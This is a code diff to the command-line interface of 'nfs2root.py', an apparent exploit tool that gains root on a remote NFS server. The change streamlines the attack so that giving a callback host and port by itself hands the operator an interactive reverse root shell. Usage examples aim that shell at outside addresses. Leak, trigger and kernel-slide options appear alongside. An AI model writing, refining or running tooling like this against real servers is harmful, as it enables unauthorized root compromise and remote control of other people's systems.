@@ -20,7 +20,7 @@ Modes
 
 Examples
   ./nfs2root.py 10.0.3.50                      # remote-only root, proof file
-  ./nfs2root.py 10.0.3.50 2049 exploit --payload shell --shell-port 4444
+  ./nfs2root.py 10.0.3.50 --shell-host 198.51.100.7 --shell-port 4444
   ./nfs2root.py 10.0.3.50 leak --slide 0x3aa00000 --spray 8
   ./nfs2root.py 10.0.3.50 trigger --cached 80 --cached 100
   ./nfs2root.py 10.0.3.50 exploit --kc --slide-force truth   # INSTRUMENTED
@@ -486,7 +486,7 @@ def build_parser():
   nfs2root.py 10.0.3.50
   nfs2root.py 127.0.0.1 12049 exploit
   nfs2root.py 10.0.3.50 --export /export/nfs
-  nfs2root.py 127.0.0.1 12049 exploit --payload shell --shell-host 10.0.2.2 --shell-port 4444
+  nfs2root.py 127.0.0.1 12049 exploit --shell-host 10.0.2.2 --shell-port 4444
   nfs2root.py 10.0.3.50 leak --slide 0x3aa00000
 
 The callback address is handed to the helper through the NFS export: the
@@ -529,8 +529,6 @@ attacker needs no local file on the server.
     g.add_argument("--export", default=None, metavar="DIR",
                    help="server-side export directory (default /srv/nfs/shared); "
                         "the helper and the proof/config files live there")
-    g.add_argument("--payload", choices=("id", "shell"), default=None,
-                   help="id: proof file; shell: reverse root shell (default id)")
     g.add_argument("--cmd", default=None,
                    help="helper command written by the root callback "
                         "(default /srv/nfs/shared/x)")
@@ -553,13 +551,13 @@ attacker needs no local file on the server.
     g.add_argument("--shell-host", default=None,
                    help="host the reverse shell connects back to")
     g.add_argument("--shell-port", type=_port0, default=None,
-                   help="reverse-shell listener port")
+                   help="reverse-shell listener port; with --shell-host, the "
+                        "run hands over an interactive root shell instead of "
+                        "only writing the proof file")
     g.add_argument("--shell-bind", default=None,
                    help="listener bind address (default 0.0.0.0)")
     g.add_argument("--shell-timeout", type=float, default=None,
                    help="seconds to accept/probe the shell (default 20)")
-    g.add_argument("--shell-interactive", action="store_true",
-                   help="relay stdin/stdout to the root shell")
     g.add_argument("--shell-cfg", default=None,
                    help="file read by the helper for shell host/port "
                         "(default /tmp/tf_shell)")
@@ -654,8 +652,12 @@ def main(argv=None):
     if args.slide_force is not None and not args.kc:
         warn("--slide-force without --kc is still instrumented (forced slide)")
 
+    if bool(args.shell_host) != bool(args.shell_port):
+        parser.error("--shell-host and --shell-port must be given together")
+    shell_mode = args.shell_port is not None
+
     if mode in LOCAL_MODES:
-        if args.payload or args.cmd or args.proof or args.shell_port:
+        if args.cmd or args.proof or shell_mode:
             warn("endgame flags ignored in %s mode" % mode)
         cached = args.cached or ([100] if mode == "leak" else [80])
         if mode == "leak":
@@ -730,7 +732,7 @@ def main(argv=None):
             args.proof = export_dir + "/p"
         env["TF_EXPORT_DIR"] = applied["TF_EXPORT_DIR"] = export_dir
     mapping = {
-        "TF_PAYLOAD": args.payload,
+        "TF_PAYLOAD": "shell" if shell_mode else None,
         "TF_CMD": args.cmd,
         "TF_PROOF": args.proof,
         "TF_RETRIES": None if args.retries is None else str(args.retries),
@@ -758,7 +760,9 @@ def main(argv=None):
         env["TF_NO_TRIGGER"] = applied["TF_NO_TRIGGER"] = "1"
     if args.no_impl_names:
         env["TF_IMPL_NAMES"] = applied["TF_IMPL_NAMES"] = "0"
-    if args.shell_interactive:
+    if shell_mode:
+        # Giving a callback address means the operator wants the shell itself:
+        # the harness listens on --shell-port and relays its stdio here.
         env["TF_SHELL_INTERACTIVE"] = applied["TF_SHELL_INTERACTIVE"] = "1"
     env["TF_QUIET"] = applied["TF_QUIET"] = "0" if args.verbose else "1"
     if args.kc:
